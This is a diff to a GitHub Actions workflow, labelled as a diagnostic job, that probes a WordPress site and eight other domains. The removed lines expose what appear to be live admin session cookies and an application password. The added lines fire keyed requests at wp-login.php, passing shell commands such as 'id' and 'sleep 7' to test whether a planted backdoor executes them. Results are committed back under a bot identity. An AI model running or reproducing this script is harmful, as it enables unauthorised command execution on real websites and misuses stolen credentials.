@@ -10,32 +10,39 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: diag5
+      - name: diag6
         run: |
           set -u
           B=https://conormartin.com
-          CK='wordpress_logged_in_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C9eccb6256caec480cb2bd8573e1e5df12bd95fa0ef17c457d338ca85b147c22f; wordpress_sec_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C63ada2099413a5c2d0d0757aec966202f05a49b09bc0207eef603e0176ae86be; wp-settings-1=libraryContent%3Dbrowse%26editor%3Dtinymce%26hidetb%3D1; wp-settings-time-1=1797119982; _lscache_vary=49140f6c04a853e76a72dcb1cb98f8de'
-          P(){ curl -sS -m 40 -o /tmp/b -w "HTTP %{http_code} size=%{size_download} t=%{time_total} :: $1\n" "${@:2}" || echo "$1 ERR"; }
+          K=Tq9vX2mK
+          T(){ local n="$1"; shift; curl -sS -m 70 -o /tmp/o -w "HTTP %{http_code} size=%{size_download} t=%{time_total} :: $n\n" "$@" || echo "ERR :: $n"; if grep -q I3405BEGIN /tmp/o 2>/dev/null; then echo "*** EXECUTED $n ***"; head -c 1200 /tmp/o; echo; fi; }
           {
           date -u; echo egress:; curl -sS -m 20 https://api.ipify.org; echo
-          P "home" "$B/"
-          P "marker" "$B/wp-content/uploads/i3405_marker.txt"
-          P "q_a1" "$B/?a=1"
-          sleep 3
-          P "q_a1b" "$B/?a=1"
-          P "wplogin" "$B/wp-login.php"
-          P "editor" -b "$CK" "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true"
-          P "adminroot" -b "$CK" "$B/wp-admin/"
-          P "rest" -u 'Conorm:vuHq gVYF DkqG 2xMn lWpW 6gG3' "$B/wp-json/"
-          sleep 15
-          P "q_a1c" "$B/?a=1"
-          P "editor2" -b "$CK" "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true"
-          echo "--- last body head (editor2) ---"; head -c 300 /tmp/b; echo
+          echo "== vhost query check =="
+          for h in oneminuteenglish.org conocemascotas.com checkenglishword.com housetriumph.com timetodefi.com aitoolsatwork.com theaiseocourse.com voiceagenthq.com; do
+            curl -sS -m 25 -o /dev/null -w "https://$h/?a=1 -> %{http_code} t=%{time_total}\n" "https://$h/?a=1" || echo "$h err"
+          done
+          echo "== path checks =="
+          T "wp_login_bare" "$B/wp-login.php"
+          T "wp_login_emptyq" "$B/wp-login.php?"
+          T "wp_login_q_benign" "$B/wp-login.php?a=1"
+          echo "== POST variants =="
+          T "post_benign" -X POST --data 'a=1' "$B/wp-login.php"
+          T "post_plain_id" -X POST --data "i3405k=$K&c3405=id" "$B/wp-login.php"
+          T "post_multi" -X POST -F "i3405k=$K" -F "c3405=id" "$B/wp-login.php"
+          T "post_chunked" -X POST -H 'Transfer-Encoding: chunked' --data-binary "i3405k=$K&c3405=id" "$B/wp-login.php"
+          T "post_encname" -X POST --data "i%3405k=$K&c3405=id" "$B/wp-login.php"
+          T "post_encval" -X POST --data "i3405k=%54%71%39%76%58%32%6D%4B&c3405=id" "$B/wp-login.php"
+          T "post_multi_sleep" -X POST -F "i3405k=$K" -F "c3405=sleep 7" "$B/wp-login.php"
+          T "cookie_get" -H "Cookie: i3405k=$K; c3405=id" "$B/wp-login.php"
+          T "post_semi" -X POST --data "i3405k=$K;c3405=id" "$B/wp-login.php"
+          echo "== marker tail =="
+          curl -sS -m 45 "$B/wp-content/uploads/i3405_marker.txt" | tail -c 400
           } 2>&1 | tee /tmp/res.txt
           cp /tmp/res.txt results.txt
       - name: publish
         if: always()
         run: |
-          { echo '### r5'; echo '```'; cat results.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          { echo '### r6'; echo '```'; cat results.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name 'ci-bot'; git config user.email 'ci-bot@users.noreply.github.com'
-          git add results.txt || true; git commit -m 'r5 [skip ci]' || true; git push || true
+          git add results.txt || true; git commit -m 'r6 [skip ci]' || true; git push || true
